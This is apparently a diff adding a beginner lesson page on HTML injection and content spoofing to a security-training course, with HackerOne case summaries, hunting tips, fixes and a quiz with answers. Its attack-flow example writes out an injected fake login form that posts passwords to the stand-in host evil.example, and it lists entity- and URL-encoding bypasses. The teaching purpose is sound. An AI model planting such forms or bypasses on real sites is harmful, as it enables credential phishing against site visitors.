@@ -1,0 +1,168 @@
+---
+title: HTML Injection & Content Spoofing
+order: 5
+chapter: "5"
+track: client-side
+difficulty: easy
+minutes: 15
+summary: When a site shows your text as part of its own page, so you can fake messages or even login forms.
+sources:
+  - title: "Coinbase HTML injection through character encoding (HackerOne #104543)"
+    url: https://hackerone.com/reports/104543
+  - title: "Within Security content spoofing on the login page (HackerOne #111094)"
+    url: https://hackerone.com/reports/111094
+questions: 4
+---
+import Task from '../../components/Task.astro';
+import AttackFlow from '../../components/AttackFlow.tsx';
+import Question from '../../components/Question.tsx';
+import RoomLink from '../../components/RoomLink.astro';
+
+<Task n={1} title="The idea">
+
+Picture a shop window where customers may pin up small notes. Someone pins a note styled exactly like the shop's own signs: *"Notice from management: refunds by phone only, call this number."* Shoppers trust it because it's in the shop's window.
+
+Websites show text that visitors wrote: reviews, comments, names, error messages. If a site puts that text into its page as **HTML**, an attacker can add their own headings, links, even a whole fake "log in again" form, and it looks like part of the real site. That's **HTML injection**.
+
+Sometimes the site turns HTML into harmless text, so tags don't work, but it still shows whatever words you choose in a trusted spot. Writing a fake official-looking message there is **content spoofing**.
+
+Neither one runs JavaScript. That's the difference from <RoomLink slug="xss">Cross-Site Scripting</RoomLink>. Both depend on fooling a person, so programs usually rate them lower, and some don't pay for them at all.
+
+**Words to know**
+
+- **Tag** — an HTML instruction in angle brackets, like `<h1>` for a big heading or `<form>` for a form.
+- **HTML injection** — getting a site to include your own HTML tags in its page.
+- **Content spoofing** — getting a site to show your own misleading text, without any tags.
+- **Phishing** — tricking people into handing over passwords or other secrets with a fake message, page or form.
+- **Social engineering** — attacks that work by fooling people rather than breaking software.
+- **HTML entity** — a code that stands for a character, like `&#60;` for `<`. Browsers display it as the character.
+
+</Task>
+
+<Task n={2} title="Watch the attack">
+
+A site shows visitors' reviews as HTML. The attacker's "review" is really a fake login box.
+
+<AttackFlow
+  client:visible
+  title="HTML injection used for phishing"
+  actors={[
+    { id: 'attacker', label: 'Attacker', kind: 'attacker' },
+    { id: 'site', label: 'reviews.example', kind: 'server' },
+    { id: 'victim', label: "Visitor's browser", kind: 'browser' },
+    { id: 'evil', label: 'evil.example', kind: 'attacker' },
+  ]}
+  steps={[
+    {
+      from: 'attacker',
+      to: 'site',
+      label: 'Posts a "review"',
+      caption: 'The attacker posts a review that is really HTML: a heading saying "Session expired" and a password box that sends to their own site.',
+      detail: "POST /reviews HTTP/1.1\nHost: reviews.example\n\ntext=<h3>Session expired. Log in again:</h3><form action=\"https://evil.example/steal\" method=\"POST\"><input name=\"pw\" type=\"password\"><button>Log in</button></form>",
+    },
+    {
+      from: 'victim',
+      to: 'site',
+      label: 'GET /reviews',
+      caption: 'A logged-in visitor opens the reviews page.',
+    },
+    {
+      from: 'site',
+      to: 'victim',
+      label: 'Page with the form',
+      caption: "The site pastes the review into its page as HTML. The visitor sees what looks like the site's own \"log in again\" box, on the real site's address.",
+    },
+    {
+      from: 'victim',
+      to: 'evil',
+      label: 'Sends the password',
+      caption: 'The visitor types their password and presses Log in. The form sends it straight to the attacker.',
+      detail: 'POST /steal HTTP/1.1\nHost: evil.example\n\npw=hunter2',
+    },
+  ]}
+/>
+
+No JavaScript ran at any point. The whole attack relied on the visitor trusting the page.
+
+</Task>
+
+<Task n={3} title="Real cases">
+
+### Coinbase: HTML hidden as entities (2015, $200)
+
+Coinbase let users write reviews of apps. It removed HTML tags from reviews, so typing `<h1>This is a test</h1>` just showed the words.
+
+A hacker wrote the same tags as **HTML entities** instead: every character as its number code, starting with `&#60;` for `<`. Coinbase's filter didn't recognise those as tags and let them through. Then, when showing the review, the page turned the codes back into real characters, so they became working HTML. He used it to show a username box and a password box inside a review.
+
+Because it only works if someone is fooled into typing their password, Coinbase paid less than for a bug that needs no help from the victim.
+
+**Lesson:** if plain tags are blocked, try encoded versions. A free tool like CyberChef can encode and decode text in many formats.
+
+### Within Security: an error message you could rewrite (2016, $250)
+
+Within Security was a HackerOne security news site built with WordPress. When a login failed, its login page showed an error message taken straight from the address: `wp-login.php?error=access_denied`.
+
+A hacker replaced `access_denied` with a message of their own, along the lines of *"Your account has been hacked. Please call this number or email this address."* The site showed it above the login form, looking like an official warning. No HTML was needed, so this was content spoofing. It paid the program's minimum bounty.
+
+**Lesson:** look for address parameters whose text appears on the page.
+
+</Task>
+
+<Task n={4} title="Spot it / stop it">
+
+**Where hunters look**
+
+- Anywhere your words appear on a page: reviews, comments, profile fields, search results, error and status messages.
+- Try a harmless tag such as `<b>test</b>`. If "test" shows in bold, the site is including your HTML.
+- If tags are removed, try encoded versions: HTML entities (`&#60;b&#62;test`) and URL encoding (`%3Cb%3Etest`).
+- Text that comes straight from the address bar, like `?error=` or `?message=`, is a classic content-spoofing spot.
+- If HTML works, check whether scripts run too. That would be <RoomLink slug="xss">Cross-Site Scripting</RoomLink>, a far more serious bug.
+- Test safely: use obviously fake test text, and never build a form that really collects anyone's password.
+
+**How developers fix it**
+
+- Encode visitors' text before putting it in a page, so tags show as text (the same fix as for XSS).
+- Decode first, then clean. Coinbase cleaned the text and decoded it afterwards, which brought the tags back to life.
+- Don't print messages taken from the address. Send a short code like `error=1` and show a fixed message the site wrote itself.
+
+</Task>
+
+<Task n={5} title="Check yourself">
+
+<Question
+  id="html-vs-xss"
+  room="html-injection"
+  client:visible
+  prompt="A site lets you add your own HTML tags to its page, but no JavaScript runs. Is that HTML injection or XSS?"
+  answer={['HTML injection', 'html-injection', 'html']}
+  hint="XSS needs code that runs."
+/>
+
+<Question
+  id="html-phishing"
+  room="html-injection"
+  client:visible
+  prompt="Tricking people into handing over passwords with a fake message or form is called ___."
+  answer={['phishing']}
+  hint="It sounds like a sport with a rod and a line."
+/>
+
+<Question
+  id="html-entity"
+  room="html-injection"
+  client:visible
+  prompt={"Which HTML entity stands for the < character, as used in the Coinbase case?"}
+  answer={['&#60;', '&#060;', '&lt;']}
+  hint="It's in the Words to know list."
+/>
+
+<Question
+  id="html-error-param"
+  room="html-injection"
+  client:visible
+  prompt="In the Within Security case, which address parameter's text appeared on the login page?"
+  answer={['error', 'the error parameter', 'error parameter']}
+  hint="Its normal value was access_denied."
+/>
+
+</Task>
